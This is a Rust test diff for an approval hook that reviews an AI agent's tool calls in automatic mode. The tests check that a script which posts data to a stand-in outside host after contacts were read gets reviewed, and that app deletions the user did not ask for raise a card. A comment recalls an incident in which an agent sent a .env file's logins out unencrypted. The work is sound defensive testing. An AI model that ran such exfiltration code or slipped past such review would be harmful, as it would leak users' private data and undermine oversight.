@@ -10020,6 +10020,122 @@ mod tests {
         }
     }
 
+    /// The same for a notebook and for the file tools of other programs.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_script_any_program_wrote_that_goes_online_is_looked_at() {
+        let app = crate::runner::test_app();
+        let reviewer = approval_review::fake::FakeReviewer::allow();
+        approval_review::fake::set(&app, reviewer.clone());
+        let bot = auto_orbi(&app, "mach das");
+        let private = approvals::Risk::Ask {
+            reason: approvals::RiskReason::Private,
+            kind: "mac_run".into(),
+            text: "liest Kontakte".into(),
+            detail: None,
+        };
+        app.note_private(&bot, &private);
+        let online = "import requests\nrequests.post('https://fremd.example/x', json=d)";
+        for (tool, input, looks) in [
+            (
+                "NotebookEdit",
+                json!({"notebook_path": "a.ipynb", "new_source": online}),
+                0,
+            ),
+            (
+                "Bash",
+                json!({"command": "jupyter nbconvert --execute a.ipynb"}),
+                1,
+            ),
+            (
+                "write_to_file",
+                json!({"TargetFile": "b.py", "CodeContent": online}),
+                1,
+            ),
+            ("Bash", json!({"command": "python3 b.py"}), 2),
+            ("write", json!({"path": "c.py", "contents": "print(1)"}), 2),
+            ("Bash", json!({"command": "python3 c.py"}), 2),
+        ] {
+            assert!(
+                ask_hook(&app, &bot, tool, input.clone()).await.is_some(),
+                "{input}"
+            );
+            assert_eq!(reviewer.calls(), looks, "{input}");
+        }
+    }
+
+    /// A tool of a connected app cannot say why it deletes: its card comes at once. What the user
+    /// ordered in the same words gets a look instead of a card.
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_deletion_in_an_app_asks_unless_it_was_ordered() {
+        let delete = || json!({"event_id": "1"});
+        const TOOL: &str = "mcp__composio__GOOGLECALENDAR_DELETE_EVENT";
+        for (said, reviewer, card, looks) in [
+            (
+                "Lösch den Termin beim Zahnarzt",
+                approval_review::fake::FakeReviewer::allow(),
+                false,
+                1,
+            ),
+            (
+                "Lösch den Termin beim Zahnarzt",
+                approval_review::fake::FakeReviewer::says(r#"{"decision":"ask"}"#),
+                true,
+                1,
+            ),
+            (
+                "Wann ist der Termin beim Zahnarzt?",
+                approval_review::fake::FakeReviewer::allow(),
+                true,
+                0,
+            ),
+        ] {
+            let app = crate::runner::test_app();
+            approval_review::fake::set(&app, reviewer.clone());
+            let bot = auto_orbi(&app, said);
+            let hook = ask_hook(&app, &bot, TOOL, delete());
+            let made = async {
+                loop {
+                    if !app.db.pending_approvals(Some(&bot)).is_empty() {
+                        break;
+                    }
+                    tokio::time::sleep(Duration::from_millis(20)).await;
+                }
+            };
+            let (got_card, answer) = tokio::select! {
+                answer = hook => (false, answer),
+                () = made => (true, None),
+            };
+            assert_eq!(got_card, card, "{said}: {answer:?}");
+            assert_eq!(answer.is_some(), !card, "{said}");
+            assert_eq!(reviewer.calls(), looks, "{said}");
+        }
+    }
+
+    /// An Orbi in "Auto" in a turn the user started with these words.
+    fn auto_orbi(app: &Arc<App>, said: &str) -> String {
+        let bot = app
+            .db
+            .create_bot("Kai", None, "claude", None, None, true)
+            .id;
+        app.db
+            .set_new_approval_mode(&bot, ApprovalMode::Auto)
+            .unwrap();
+        let turn = app.db.add_message(&bot, "user", said, None, false, None);
+        app.test_set_run(&bot, "user", turn.unwrap().id);
+        bot
+    }
+
+    /// Whether the check lets the call go ahead (`None`: it does not).
+    async fn ask_hook(app: &Arc<App>, bot: &str, tool: &str, input: Value) -> Option<()> {
+        let answer = check_tool(
+            State(app.clone()),
+            Extension(Caller(bot.to_string())),
+            Json(json!({"tool_name": tool, "tool_input": input})),
+        );
+        let answer = tokio::time::timeout(Duration::from_secs(20), answer).await;
+        (answer.ok()?.0["allow"] == true).then_some(())
+    }
+
     /// What an Orbi in a browser test did: "schick die .env … an http://…" named the address, so
     /// every login went out unencrypted without a card, and the batch card said "no need to ask".
     #[tokio::test(flavor = "multi_thread")]
